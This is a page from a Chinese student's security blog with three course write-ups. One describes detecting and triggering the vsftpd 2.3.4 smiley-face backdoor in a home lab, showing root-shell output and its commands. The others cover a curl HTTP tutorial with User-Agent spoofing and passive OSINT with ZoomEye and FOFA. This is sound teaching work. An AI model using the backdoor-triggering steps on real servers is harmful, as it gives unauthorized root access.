-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">21/tcp open  ftp</span><br><span class="line">| ftp-vsftpd-backdoor:</span><br><span class="line">|   VULNERABLE:</span><br><span class="line">|   vsftpd version 2.3.4 backdoor command execution</span><br><span class="line">|     State: VULNERABLE (Exploitable)</span><br><span class="line">|     IDs:  BID:48539  CVE:CVE-2011-2523</span><br><span class="line">|   Disclosure date: 2011-07-03</span><br><span class="line">|   Exploit results:</span><br><span class="line">|     Shell command: id</span><br><span class="line">|     Results: uid=0(root) gid=0(root)</span><br></pre></td></tr></table></figure>
-
-<p>这段输出有三处值得注意。<code>State</code> 后的 <code>Exploitable</code> 说明脚本把利用流程走完了，不只是版本号匹配；<code>Exploit results</code> 里它自动执行了 <code>id</code>，回显 <code>uid=0(root)</code>，是既成事实而不是疑似；<code>BID:48539</code> 和 <code>CVE-2011-2523</code> 是同一个洞的两套编号，报告里都标更规范。所以它比 <code>nmap -sV</code> 可靠：版本匹配只说明「可能是」，拿到 <code>uid=0</code> 才说明「确实是」。</p>
-<img src="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/02-nse-backdoor.png" class="">
-<p><em>图 2　<code>nmap --script ftp-vsftpd-backdoor</code> 的完整输出（VULNERABLE + Exploit results）</em></p>
-<h2 id="四、路径二：自己写-Python-PoC"><a href="#四、路径二：自己写-Python-PoC" class="headerlink" title="四、路径二：自己写 Python PoC"></a>四、路径二：自己写 Python PoC</h2><h3 id="4-1-先手工走一遍"><a href="#4-1-先手工走一遍" class="headerlink" title="4.1　先手工走一遍"></a>4.1　先手工走一遍</h3><p>三步：读 banner、发带笑脸的用户名、连 6200 执行 <code>id</code>。手工走不通，代码一定也跑不通，而且到时候分不清是脚本写错还是环境有问题。</p>
-<p>发完笑脸后 FTP 的应答靠不住——同一条命令，我见过 <code>500 OOPS</code>、<code>530 Login incorrect</code>，也有过直接超时。原因是后门在服务器解析用户名那一瞬间就 fork 出去了，与登录成不成功无关。唯一判据是：6200 能不能连上。</p>
-<h3 id="4-2-第一版：探测把后门用掉了"><a href="#4-2-第一版：探测把后门用掉了" class="headerlink" title="4.2　第一版：探测把后门用掉了"></a>4.2　第一版：探测把后门用掉了</h3><p>第一版先探测 6200 是否开放，再决定要不要执行命令，跑出来是这样：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">触发前 6200 端口：closed</span><br><span class="line">触发后 6200 端口：open</span><br><span class="line">[!] 连接失败: [Errno 104] Connection reset by peer</span><br></pre></td></tr></table></figure>
-
-<p>那句「触发后 open」是我用一条真实 TCP 连接测出来的，问题就在这儿。后门的结构是：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bind(6200) -&gt; listen -&gt; accept（只有一次） -&gt; execl(&quot;/bin/sh&quot;)</span><br></pre></td></tr></table></figure>
-
-<p>探测一握手，就把这唯一一次 <code>accept</code> 用掉了，后门把 shell 挂在那条探测连接上；脚本随即 close，shell 收到 EOF 退出。第三步真去连时已经没人在听，内核回了一个 RST——这就是 <code>Errno 104</code>。</p>
-<p>靶机没问题，是我的检测代码把要检测的东西先消耗掉了。</p>
-<h3 id="4-3-改法：把探测和利用合成一次连接"><a href="#4-3-改法：把探测和利用合成一次连接" class="headerlink" title="4.3　改法：把探测和利用合成一次连接"></a>4.3　改法：把探测和利用合成一次连接</h3><p>改了三处：①删掉 6200 的端口探测，直接连上去执行 <code>id</code>，连得上就是开放；②连接失败时重新发一次笑脸再试，最多三次，因为 fork 是异步的，第一次可能还没 bind 好；③判定只看回显里有没有 <code>uid=0</code>，不再凭登录应答猜。</p>
-<p>最终 56 行，分两张截图。第一张是收包函数和触发函数：</p>
-<img src="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/03-code-talk-trigger.png" class="">
-<p><em>图 3　文件头 + talk() + trigger()</em></p>
-<p>第二张是执行函数和主流程：</p>
-<img src="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/04-code-exploit-main.png" class="">
-<p><em>图 4　exploit() + main()</em></p>
-<p>运行输出：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">[步骤1 / P9] 发送笑脸触发后门</span><br><span class="line">  banner : 220 (vsFTPd 2.3.4)</span><br><span class="line">  USER 后: 331 Please specify the password.</span><br><span class="line">  PASS 后: 530 Login incorrect</span><br><span class="line">[步骤2+3 / P10 + P11] 连接 6200 执行 id（点到为止）</span><br><span class="line">  第1次: 连接成功 | 回显: uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">[结论] 漏洞存在（VULNERABLE）</span><br></pre></td></tr></table></figure>
-
-<p><code>PASS 后</code> 那一行是登录失败，但后门照样开了，正好印证 4.1 的结论。</p>
-<img src="/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/05-poc-output.png" class="">
-<p><em>图 5　脚本完整运行输出（结论 VULNERABLE）</em></p>
-<h2 id="五、踩坑记录"><a href="#五、踩坑记录" class="headerlink" title="五、踩坑记录"></a>五、踩坑记录</h2><ul>
-<li><strong>坑一</strong>：<code>recv</code> 不设超时，读不到数据就永远阻塞，看起来像程序卡死。给 socket 设上 <code>settimeout</code>，超时就返回已读到的部分。</li>
-<li><strong>坑二</strong>：以为端口 open 就等于漏洞可利用，其实那是我自己造出来的一条连接。</li>
-<li><strong>坑三</strong>：对着不同回显猜结论。<code>500 OOPS</code>、超时、<code>530</code> 我都分别编过解释，结果它们指向同一件事。</li>
-</ul>
-<h2 id="附：文中涉及的命令"><a href="#附：文中涉及的命令" class="headerlink" title="附：文中涉及的命令"></a>附：文中涉及的命令</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 靶机定位</span></span><br><span class="line">nmap -p 21 --open 192.168.64.0/24</span><br><span class="line"></span><br><span class="line"><span class="comment"># 课件指定检测</span></span><br><span class="line">nmap --script ftp-vsftpd-backdoor -p 21 192.168.64.3</span><br><span class="line"></span><br><span class="line"><span class="comment"># 自写 PoC</span></span><br><span class="line">python3 vsftpd234_poc.py 192.168.64.3</span><br></pre></td></tr></table></figure>
-
-<blockquote>
-<p>本文实验仅在自己的虚拟靶机上进行，未对任何真实系统发起扫描。</p>
-</blockquote>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/02/vsftpd-%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E6%A3%80%E6%B5%8BPoC/" data-id="cuidgyB5KgKfekbso-hASivnf" data-title="vsftpd 2.3.4「笑脸漏洞」检测 PoC" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Metasploit/" rel="tag">Metasploit</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Nmap/" rel="tag">Nmap</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" rel="tag">漏洞扫描</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-curl-亲手拆开一次HTTP请求" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/" class="article-date">
-  <time class="dt-published" datetime="2026-11-02T20:50:00.000Z" itemprop="datePublished">2026-11-02</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/">用 curl 亲手拆开一次 HTTP 请求</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>《主动扫描》课后实践。</p>
-<h2 id="一、目的"><a href="#一、目的" class="headerlink" title="一、目的"></a>一、目的</h2><p>ch4 讲了 nmap、dirb、whatweb 这几个工具，它们底层干的是同一件事——发一个请求，看对方怎么回。curl 就是我亲手去干这件事：请求方法、请求头、请求体，全都由我自己写。</p>
-<p>这次我想验证一个具体的问题：能不能用 curl 手工复现一次 whatweb 那种「网站指纹识别」。</p>
-<h2 id="二、环境"><a href="#二、环境" class="headerlink" title="二、环境"></a>二、环境</h2><ul>
-<li>攻击机：Kali Linux（VMware 虚拟机，内网 IP <code>192.168.64.4</code>）</li>
-<li>目标：<code>www.baidu.com</code> 与 <code>httpbin.org</code> 两个公开站点</li>
-<li>curl 版本：8.20.0</li>
-</ul>
-<p>本次所有请求都只针对公开网站和公开测试接口，没有对任何未授权的系统发起过测试。</p>
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/01-curl-version.png" class="">
-<p><em>图 1  curl –version</em></p>
-<h2 id="三、六个练习"><a href="#三、六个练习" class="headerlink" title="三、六个练习"></a>三、六个练习</h2><h3 id="3-1-抓网页源码：curl-拿到的是什么"><a href="#3-1-抓网页源码：curl-拿到的是什么" class="headerlink" title="3.1  抓网页源码：curl 拿到的是什么"></a>3.1  抓网页源码：curl 拿到的是什么</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl -s https://www.baidu.com | <span class="built_in">head</span> -20</span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/02-curl-source.png" class="">
-<p><em>图 2  抓取网页源码</em></p>
-<p><strong>结论</strong>：curl 拿到的是原始响应体，浏览器是在这堆字符之上再做解析、执行脚本、渲染成页面的。平时我们看网页，看到的是「渲染后的结果」；curl 让我看到了网页的源码。</p>
-<p>这也解释了一个现象——同一张网页，右键「查看源代码」和浏览器里看到的差别很大，正是因为前者才是服务器真正发过来的东西。</p>
-<h3 id="3-2-只看响应头：这一步和-whatweb-是同一件事"><a href="#3-2-只看响应头：这一步和-whatweb-是同一件事" class="headerlink" title="3.2  只看响应头：这一步和 whatweb 是同一件事"></a>3.2  只看响应头：这一步和 whatweb 是同一件事</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl -I https://www.baidu.com</span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/03-curl-headers.png" class="">
-<p><em>图 3  只看响应头</em></p>
-<p>这段输出里有两处值得说。</p>
-<p>第一，<code>Server</code> 头只回了 <code>bfe</code>，没有版本号。我查到的常见示例是 <code>bfe/1.0.8.18</code> 这种带版本的写法，而我这里只有 <code>bfe</code>。bfe 是百度自研的接入层，不返回版本号不是它「坏了」，而是有意隐藏——不告诉外面自己跑的是哪一版，别人就没法照着版本号去找对应的已知漏洞。反过来，一个站点 <code>Server</code> 头带完整版本号，说明运维没做过基础加固。<code>Server</code> 头是服务器自己写的，可以随便改，所以真正做评估时不能只靠这一个头，要看一排特征一起对。</p>
-<p>第二，<code>Content-Length: 0</code> 并不代表页面是空的。因为 <code>-I</code> 发的是 HEAD 请求，只要求响应头、不要正文，长度当然是 0。想看真正的正文大小，就得不带 <code>-I</code>。</p>
-<p><strong>结论</strong>：<code>curl -I</code> 手工看 <code>Server</code> 头，和 whatweb 自动识别网站指纹，是同一个思路，只是一手动、一自动。</p>
-<h3 id="3-3-看完整握手：一个参数看穿-HTTP-报文结构"><a href="#3-3-看完整握手：一个参数看穿-HTTP-报文结构" class="headerlink" title="3.3  看完整握手：一个参数看穿 HTTP 报文结构"></a>3.3  看完整握手：一个参数看穿 HTTP 报文结构</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl -v https://www.baidu.com 2&gt;&amp;1 | <span class="built_in">head</span> -60</span><br></pre></td></tr></table></figure>
-
-<p>这里踩了个坑，问题出在 Linux 的一个基础机制：程序其实有两个输出口，而管道 <code>|</code> 只接管其中一个（1 号口）。2 号口不经过管道处理，直接送到屏幕上。<code>curl -v</code> 就是这样分流的：网页正文走 1 号口，<code>* Trying...</code>、<code>&gt; GET /</code>、<code>&lt; HTTP/1.1 200</code> 这些调试信息全部走 2 号口。这样一来，你想看的（前 60 行里带 <code>&gt;</code> 和 <code>&lt;</code> 的那部分）被 <code>head</code> 截掉了，你不想看的（几百行 <code>* TLSv1.2</code>）全都刷在屏幕上。必须写 <code>2&gt;&amp;1</code> 把错误流合并进标准输出，<code>head</code> 才拦得住。</p>
-<p>输出里以 <code>*</code> 开头的是 curl 自己的调试信息，<code>&gt;</code> 是我发出去的请求头，<code>&lt;</code> 是对方回的响应头。</p>
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/04-handshake-up.png" class="">
-<p><em>图 4  完整握手过程（上）</em></p>
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/04-handshake-down.jpeg" class="">
-<p><em>图 4  完整握手过程（下）</em></p>
-<p><strong>第一，先撞 IPv6 再回退 IPv4。</strong> 日志里先出现 <code>Immediate connect fail for 2408:... : Network is unreachable</code>，连着两条，然后才 <code>Trying 157.148.69.151:443</code>。原因是我的 Kali 没配 IPv6，curl 按顺序先试 IPv6，直接不通，再回退到 IPv4 才连上。</p>
-<p><strong>第二，TLS 1.3 发起，最后协商成 1.2。</strong> 日志里先是 <code>TLSv1.3 (OUT), TLS handshake, Client hello</code>，也就是我的客户端支持并优先尝试 TLS 1.3；但往下看会发现 <code>TLSv1.2 (IN), TLS handshake, Certificate</code>，最后一行 <code>SSL connection using TLSv1.2 / ECDHE-RSA-AES128-GCM-SHA256</code>。这是 TLS 的正常机制：双向协商，取双方都支持的最高版本。顺带还读到了证书信息。</p>
-<p><strong>第三，一条连接的四元组。</strong> 最后有 <code>Established connection to www.baidu.com (157.148.69.151 port 443) from 192.168.64.4 port 36246</code>。目标 IP 加 443 端口，源 IP 是我这台 Kali 随机分配的高端口。说到底，扫描器要探的就是这个「IP + 端口」，其余都是在这条连接上做的事。</p>
-<p>程序的两个出口：</p>
-<table>
-<thead>
-<tr>
-<th>编号</th>
-<th>名字</th>
-<th>是什么</th>
-<th>默认去向</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>0</td>
-<td>stdin 标准输入</td>
-<td>你喂给程序的东西</td>
-<td>键盘</td>
-</tr>
-<tr>
-<td>1</td>
-<td>stdout 标准输出</td>
-<td>程序的正常结果</td>
-<td>屏幕</td>
-</tr>
-<tr>
-<td>2</td>
-<td>stderr 标准错误</td>
-<td>报错信息和调试信息</td>
-<td>屏幕</td>
-</tr>
-</tbody></table>
-<h3 id="3-4-下载文件：-o-和-O-的区别"><a href="#3-4-下载文件：-o-和-O-的区别" class="headerlink" title="3.4  下载文件：-o 和 -O 的区别"></a>3.4  下载文件：-o 和 -O 的区别</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">$ curl -o baidu.html https://www.baidu.com</span><br><span class="line">$ curl -O https://nginx.org/download/nginx-1.24.0.tar.gz</span><br><span class="line">$ <span class="built_in">ls</span> -lh baidu.html nginx-1.24.0.tar.gz</span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/05-download.png" class="">
-<p><em>图 5  下载并核对文件</em></p>
-<p><code>-o</code>（小写）是自己起名字，<code>-O</code>（大写）是沿用对方 URL 里的文件名。<code>ls -lh</code> 证明文件真的落到了磁盘上。</p>
-<h3 id="3-5-带参数发-GET"><a href="#3-5-带参数发-GET" class="headerlink" title="3.5  带参数发 GET"></a>3.5  带参数发 GET</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl <span class="string">&quot;http://httpbin.org/get?user=test&amp;pwd=123&quot;</span></span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/06-get-params.png" class="">
-<p><em>图 6  带参数 GET 请求</em></p>
-<p>返回的 JSON 里，<code>args</code> 字段把两个参数原样回显了，<code>method</code> 是 GET，<code>url</code> 里也能看到完整参数。</p>
-<p><strong>结论</strong>：GET 的参数是明文拼在 URL 上的，谁都能看见，也能随手改。这正是后面学 SQL 注入的前提——参数完全可控。</p>
-<h3 id="3-6-POST-与伪装-User-Agent"><a href="#3-6-POST-与伪装-User-Agent" class="headerlink" title="3.6  POST 与伪装 User-Agent"></a>3.6  POST 与伪装 User-Agent</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl -X POST -d <span class="string">&quot;username=admin&amp;password=123456&quot;</span> http://httpbin.org/post</span><br></pre></td></tr></table></figure>
-
-<p>返回的 JSON 里能看到这两行：</p>
-<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">&quot;Content-Type&quot;</span><span class="punctuation">:</span> <span class="string">&quot;application/x-www-form-urlencoded&quot;</span><span class="punctuation">,</span></span><br><span class="line"><span class="attr">&quot;form&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span> <span class="attr">&quot;password&quot;</span><span class="punctuation">:</span> <span class="string">&quot;123456&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;username&quot;</span><span class="punctuation">:</span> <span class="string">&quot;admin&quot;</span> <span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
-
-<p><code>-d</code> 会自动把请求方法改成 POST，并补上 <code>Content-Type: application/x-www-form-urlencoded</code>。返回里的 <code>form</code> 字段说明服务端确实收到了这两个字段。</p>
-<p>然后是伪装 UA。</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ curl -A <span class="string">&quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64)&quot;</span> -v https://www.baidu.com 2&gt;&amp;1 | grep -i <span class="string">&quot;user-agent&quot;</span></span><br></pre></td></tr></table></figure>
-
-<img src="/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/07-user-agent.png" class="">
-<p><em>图 7  伪装 User-Agent 的请求头证据</em></p>
-<p>这条 <code>&gt; User-Agent</code> 才是真的证据：请求头确实从默认的 <code>curl/8.20.0</code> 变成了浏览器的 UA。</p>
-<p>默认的 <code>curl/8.20.0</code> 一眼就能看出「这不是浏览器」。有些站点会按 UA 判断来访者，看到 curl 就直接拒绝，或者返回一个假页面糊弄你。扫描器伪装 UA 就是为了不被这么挡在门外——这也是后面学各种「绕过」的起点。UA 是客户端单方面声明的信息，服务端无法验证。</p>
-<h2 id="四、做完之后的总结"><a href="#四、做完之后的总结" class="headerlink" title="四、做完之后的总结"></a>四、做完之后的总结</h2><table>
-<thead>
-<tr>
-<th>工具</th>
-<th>它其实在干什么</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>whatweb</td>
-<td>反复发请求，比对 Server、X-Powered-By 等响应头，猜对方是什么</td>
-</tr>
-<tr>
-<td>dirb</td>
-<td>拿字典拼 URL，一条条发 GET，看哪个回 200 而不是 404</td>
-</tr>
-<tr>
-<td>curl</td>
-<td>上面两个工具的地基——一个请求，由你自己发</td>
-</tr>
-</tbody></table>
-<p><strong>问：<code>curl -I</code> 和 <code>curl -v</code> 都能看到服务端信息，什么时候用哪个？</strong></p>
-<p><strong>答</strong>：想要一个干净结论时用 <code>-I</code>。我这次只想知道「对方是什么服务器、返回什么状态码」。想知道「这一路到底发生了什么」才用 <code>-v</code>——它把 DNS 解析、IPv6 撞墙、TLS 握手版本、证书链、甚至源端口都打出来。因此使用：<code>-I</code> 用来快速探路，<code>-v</code> 用来查问题和写记录。</p>
-<p><em>附：本文所有命令均在自己可控的环境中对公开站点执行，未针对任何第三方系统做未授权测试。</em></p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/11/02/curl-%E4%BA%B2%E6%89%8B%E6%8B%86%E5%BC%80%E4%B8%80%E6%AC%A1HTTP%E8%AF%B7%E6%B1%82/" data-id="cuid319iSmkVbrcC11Zkq-LjB" data-title="用 curl 亲手拆开一次 HTTP 请求" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/HTTP/" rel="tag">HTTP</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Kali/" rel="tag">Kali</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">主动扫描</a></li></ul>
-
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-被动扫描-网络空间搜索引擎与子域名收集" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/10/26/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F-%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%90%9C%E7%B4%A2%E5%BC%95%E6%93%8E%E4%B8%8E%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/" class="article-date">
-  <time class="dt-published" datetime="2026-10-26T21:50:00.000Z" itemprop="datePublished">2026-10-26</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/10/26/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F-%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%90%9C%E7%B4%A2%E5%BC%95%E6%93%8E%E4%B8%8E%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/">被动扫描：网络空间搜索引擎与子域名收集</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <blockquote>
-<p>课程： 被动扫描 ｜ 声明：本文所有操作均为被动信息收集（OSINT），仅查询公开数据，不与目标系统产生任何直接交互，只用于课程学习。</p>
-</blockquote>
-<h2 id="一、与-ZoomEye-功能类似的搜索引擎"><a href="#一、与-ZoomEye-功能类似的搜索引擎" class="headerlink" title="一、与 ZoomEye 功能类似的搜索引擎"></a>一、与 ZoomEye 功能类似的搜索引擎</h2><p>这类工具统称<strong>网络空间测绘&#x2F;网络空间搜索引擎</strong>：24 小时不间断扫描全网开放端口与服务指纹（组件、版本、操作系统、证书等），让我们像搜网页一样搜<strong>联网设备</strong>。</p>
-<table>
-<thead>
-<tr>
-<th>搜索引擎</th>
-<th>网址</th>
-<th>特点</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>Shodan</td>
-<td><a target="_blank" rel="noopener" href="https://www.shodan.io/">https://www.shodan.io</a></td>
-<td>美国，此类工具鼻祖，全球联网设备覆盖最广</td>
-</tr>
-<tr>
-<td>Censys</td>
-<td><a target="_blank" rel="noopener" href="https://search.censys.io/">https://search.censys.io</a></td>
-<td>美国，学术项目出身，擅长证书与主机数据分析</td>
-</tr>
-<tr>
-<td>FOFA</td>
-<td><a target="_blank" rel="noopener" href="https://fofa.info/">https://fofa.info</a></td>
-<td>国内（白帽汇），国内资产覆盖好，语法灵活</td>
-</tr>
-<tr>
-<td>Quake 360</td>
-<td><a target="_blank" rel="noopener" href="https://quake.360.net/">https://quake.360.net</a></td>
-<td>国内（360），自带命令行工具</td>
-</tr>
-<tr>
-<td>Hunter 鹰图</td>
-<td><a target="_blank" rel="noopener" href="https://hunter.qianxin.com/">https://hunter.qianxin.com</a></td>
-<td>国内（奇安信），按查询价值积分制</td>
-</tr>
-<tr>
-<td>BinaryEdge</td>
-<td><a target="_blank" rel="noopener" href="https://binaryedge.io/">https://binaryedge.io</a></td>
-<td>侧重安全评分与情报订阅</td>
-</tr>
-<tr>
-<td>Netlas</td>
-<td><a target="_blank" rel="noopener" href="https://app.netlas.io/">https://app.netlas.io</a></td>
-<td>较新的测绘引擎</td>
-</tr>
-</tbody></table>
-<p>作为对比，我在 FOFA 中用 <code>server=&quot;Apache&quot;</code> 实测，找到约 <strong>2.05 亿</strong>条结果：</p>
-<img src="/2026/10/26/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F-%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%90%9C%E7%B4%A2%E5%BC%95%E6%93%8E%E4%B8%8E%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/fofa.png" class="">
-<p><em>FOFA 搜索 server&#x3D;”Apache” 实测约 2.05 亿条结果</em></p>
-<h2 id="二、ZoomEye-实操搜索"><a href="#二、ZoomEye-实操搜索" class="headerlink" title="二、ZoomEye 实操搜索"></a>二、ZoomEye 实操搜索</h2><p>ZoomEye 语法：<strong>用 <code>=</code> ，值要加英文双引号、多个条件用 <code>&amp;&amp;</code> 连接</strong>（如 <code>app=&quot;apache&quot; &amp;&amp; ver=&quot;2.4&quot;</code>）。常用字段：<code>app</code>（组件名）、<code>ver</code>（版本）、<code>port</code>（端口）、<code>service</code>（服务）、<code>os</code>（操作系统）、<code>country/city</code>（地理位置）、<code>device</code>（设备类型）、<code>domain</code>（域名）、<code>ip/cidr</code>（IP&#x2F;网段）。</p>
-<p>实测：</p>
-<ol>
-<li><code>app=&quot;apache&quot; &amp;&amp; ver=&quot;2.4&quot;</code> —— 找到约 <strong>25,363,612</strong> 条结果（最近一年 4,448,882 条），首条即为运行 Apache httpd 2.4 的公网站点，验证了课件中”基于开源 CMS&#x2F;组件的站点一旦爆出漏洞危害很大”的观点。</li>
-</ol>
-<img src="/2026/10/26/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F-%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%90%9C%E7%B4%A2%E5%BC%95%E6%93%8E%E4%B8%8E%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/zoomeye1.png" class="">
-<p><em>ZoomEye：app&#x3D;”apache” &amp;&amp; ver&#x3D;”2.4” 实测 2500 万余条结果</em></p>
-<ol start="2">
-<li><code>port=&quot;22&quot; &amp;&amp; country=&quot;china&quot;</code> —— 找到约 <strong>19,305,160</strong> 条结果（最近一年 5,327,367 条），可以看到大量开放 SSH 服务的主机（首条 145.40.124.149:22，Banner 为 SSH-2.0-OpenSSH_10.0p2），说明公网上暴露的服务远比想象的少管理得多。</li>
-</ol>
-<img src="/2026/10/26/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F-%E7%BD%91%E7%BB%9C%E7%A9%BA%E9%97%B4%E6%90%9C%E7%B4%A2%E5%BC%95%E6%93%8E%E4%B8%8E%E5%AD%90%E5%9F%9F%E5%90%8D%E6%94%B6%E9%9B%86/zoomeye2.png" class="">
